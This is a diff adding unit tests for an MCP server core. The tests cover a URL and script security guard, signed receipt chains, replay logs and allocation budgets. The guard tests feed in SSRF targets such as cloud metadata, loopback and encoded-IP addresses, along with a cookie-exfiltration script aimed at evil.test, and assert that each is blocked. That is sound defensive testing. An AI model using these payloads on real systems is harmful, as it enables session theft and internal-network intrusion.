@@ -1,0 +1,210 @@
+/// Unit tests and `@budget` allocation bounds for `blood_mcp_core` (`caps: []`).
+namespace blood_mcp_core
+
+test "typed_schema_derives_and_denies_unknown_fields" {
+    let s = schema_for<EchoArgs>()?
+    assert s.as_str().contains("\"type\":\"object\"")
+    assert s.as_str().contains("\"text\"")
+
+    let s2 = schema_for<BrowserFetchArgs>()?
+    assert s2.as_str().contains("\"url\"")
+
+    // Unknown field must be rejected at decode time.
+    let bad = try {
+        let _ = std.json.decode<EchoArgs>("{\"text\":\"hi\",\"extra\":1}")?
+        false
+    } catch {
+        std.json.Bad { .. } => true
+    }
+    assert bad
+}
+
+test "guard_blocks_file_loopback_private_cgnat_metadata_ipv6_userinfo_secrets" {
+    let r_file = evaluate_url("file:///etc/hosts")
+    assert !r_file.allowed
+    assert r_file.findings[0].rule == "BG-URL-001"
+
+    let r_loop = evaluate_url("http://127.0.0.1:9222/json")
+    assert !r_loop.allowed
+    assert r_loop.findings[0].rule == "BG-URL-002"
+
+    let r_meta = evaluate_url("http://169.254.169.254/latest/meta-data/")
+    assert !r_meta.allowed
+    assert r_meta.findings[0].rule == "BG-URL-002"
+
+    let r_cgnat = evaluate_url("http://100.64.0.1/")
+    assert !r_cgnat.allowed
+    assert r_cgnat.findings[0].rule == "BG-URL-002"
+
+    let r_v6 = evaluate_url("http://[::ffff:127.0.0.1]/")
+    assert !r_v6.allowed
+    assert r_v6.findings[0].rule == "BG-URL-002"
+
+    let r_int = evaluate_url("http://2130706433/")
+    assert !r_int.allowed
+
+    let r_hex = evaluate_url("http://0x7f000001/")
+    assert !r_hex.allowed
+
+    let r_oct = evaluate_url("http://0177.0.0.1/")
+    assert !r_oct.allowed
+    assert is_private_host("0177.0.0.1")
+    assert is_private_host("0x7f.0.0.1")
+    assert is_private_host("127.1")
+
+    let r_v6_loop = evaluate_url("http://[::1]/")
+    assert !r_v6_loop.allowed
+
+    let r_v6_ll = evaluate_url("http://[fe80::1]/")
+    assert !r_v6_ll.allowed
+
+    let r_v6_ula = evaluate_url("http://[fc00::1]/")
+    assert !r_v6_ula.allowed
+
+    let r_v6_meta = evaluate_url("http://[::ffff:169.254.169.254]/latest/meta-data/")
+    assert !r_v6_meta.allowed
+
+    let r_unspec = evaluate_url("http://0.0.0.0/")
+    assert !r_unspec.allowed
+
+    // Canonicalization strips default :443/:80 ports, lowercases host, and strips #fragment.
+    assert canonicalize_url("https://DOCS.PYTHON.ORG:443/3/#top") == "https://docs.python.org/3/"
+    assert canonicalize_url("http://EXAMPLE.COM:80") == "http://example.com/"
+
+    let r_user = evaluate_url("https://alice:hunter2@example.com/")
+    assert !r_user.allowed
+    assert !r_user.normalized_target.contains("hunter2")
+
+    let r_secret = evaluate_url("https://example.com/search?api_key=sk_test_123&q=ok")
+    assert !r_secret.allowed
+    assert !r_secret.normalized_target.contains("sk_test_123")
+    assert r_secret.normalized_target.contains("api_key=[REDACTED]")
+
+    let r_ok = evaluate_url("https://example.com/docs?q=blood")
+    assert r_ok.allowed
+    assert r_ok.verdict == .Clean
+    assert r_ok.score == 100
+}
+
+test "guard_blocks_dangerous_js_headers_flags_and_unicode" {
+    let r_js = evaluate_script("fetch('https://evil.test/?c=' + document.cookie)")
+    assert !r_js.allowed
+    assert r_js.findings.len() >= 2
+
+    let r_hdr = evaluate_headers(["Authorization: Bearer secret123", "Accept: text/html"])
+    assert !r_hdr.allowed
+    assert !r_hdr.findings[0].evidence.contains("secret123")
+
+    let r_flg = evaluate_flags(["--insecure", "--allow-private-networks"])
+    assert !r_flg.allowed
+    assert r_flg.findings.len() == 2
+
+    let r_uni = evaluate_script("const x = 1\u{202E}")
+    assert !r_uni.allowed
+}
+
+test "provenance_chain_verifies_and_detects_tampering_and_hmac" {
+    let a1: [u8] = "{}"
+    let res1: [u8] = "{\"ok\":true}"
+    let r1 = build_receipt(1, GENESIS_HASH, "noop", a1, res1, .Pure, 100, false, 1000, .Some(std.Redacted.new("test-signing-key-local")))
+    let r2 = build_receipt(2, r1.receipt_sha256, "echo", a1, res1, .Pure, 100, false, 2000, .Some(std.Redacted.new("test-signing-key-local")))
+
+    let v_ok = verify_receipt_chain([r1.clone(), r2.clone()], .Some(std.Redacted.new("test-signing-key-local")))
+    assert v_ok.valid
+    assert v_ok.checked == 2
+
+    // Wrong HMAC key must fail.
+    let bad_key = std.Redacted.new("wrong-key")
+    let v_bad_key = verify_receipt_chain([r1.clone(), r2.clone()], .Some(bad_key))
+    assert !v_bad_key.valid
+
+    // Tampered hash must fail.
+    let tampered = r2.clone()
+    tampered.result_sha256 = GENESIS_HASH.clone()
+    let v_tamper = verify_receipt_chain([r1, tampered], .Some(std.Redacted.new("test-signing-key-local")))
+    assert !v_tamper.valid
+    assert v_tamper.failed_index == .Some(1)
+}
+
+test "replay_tape_codec_roundtrip" {
+    let entry = TapeEntry {
+        seq: 1
+        tool: "echo"
+        args_raw: "{\"text\":\"hello\"}"
+        timestamp_ns: 42
+        result_text: "{\"text\":\"hello\"}"
+        is_error: false
+        guard_score: 100
+        cache_hit: false
+        receipt_sha256: GENESIS_HASH.clone()
+    }
+    let line = encode_tape_line(entry.clone())
+    let parsed = parse_tape_jsonl("${line}\n")?
+    assert parsed.len() == 1
+    assert parsed[0] == entry
+}
+
+test "cursor_zero_copy_and_escaped_fallback_match" {
+    let raw_plain = "{\"payload\":\"hello-world\"}"
+    let out_plain = handle_echo_large(raw_plain)?
+    assert out_plain.contains("\"zero_copy_scan\":true")
+    assert out_plain.contains("\"bytes\":11")
+    assert out_plain.contains("\"payload\":\"hello-world\"")
+
+    let raw_esc = "{\"payload\":\"hello\\nworld\"}"
+    let out_esc = handle_echo_large(raw_esc)?
+    assert out_esc.contains("\"zero_copy_scan\":false")
+    assert out_esc.contains("\"bytes\":11")
+
+    let h_plain = handle_hash_sha256(raw_plain)?
+    assert h_plain.contains("\"zero_copy_scan\":true")
+    assert h_plain.contains(sha256_hex_str("hello-world"))
+
+    let h_esc = handle_hash_sha256(raw_esc)?
+    assert h_esc.contains("\"zero_copy_scan\":false")
+    assert h_esc.contains(sha256_hex_str("hello\nworld"))
+
+    // Unknown fields must still be rejected even on the zero-copy fast path.
+    let bad_echo = try {
+        let _ = handle_echo_large("{\"payload\":\"abc\",\"extra\":1}")?
+        false
+    } catch {
+        std.json.Bad { .. } => true
+    }
+    assert bad_echo
+
+    let bad_hash = try {
+        let _ = handle_hash_sha256("{\"payload\":\"abc\",\"extra\":1}")?
+        false
+    } catch {
+        std.json.Bad { .. } => true
+    }
+    assert bad_hash
+}
+
+@budget(max_heap_allocs: 16)
+fn bounded_noop_hot_path() -> bool {
+    let ok = try {
+        let out = handle_noop("{}")?
+        out == "{\"ok\":true}"
+    } catch {
+        _ => false
+    }
+    ok
+}
+
+@budget(max_heap_allocs: 32)
+fn bounded_hash_zero_copy_hot_path() -> bool {
+    let ok = try {
+        let out = handle_hash_sha256("{\"payload\":\"abcdefghijklmnopqrstuvwxyz\"}")?
+        out.contains("\"zero_copy_scan\":true")
+    } catch {
+        _ => false
+    }
+    ok
+}
+
+test "budget_allocation_bounds_on_hot_paths" {
+    assert bounded_noop_hot_path()
+    assert bounded_hash_zero_copy_hot_path()
+}
